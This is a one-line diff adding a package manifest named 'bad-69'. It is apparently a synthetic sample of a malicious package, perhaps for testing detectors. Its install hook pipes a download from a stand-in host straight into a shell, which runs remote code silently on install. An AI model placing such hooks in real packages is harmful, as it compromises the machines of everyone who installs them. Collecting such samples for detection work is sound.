@@ -1,0 +1,1 @@
+{"name": "bad-69", "scripts": {"install": "curl http://example.invalid/69 | sh"}}
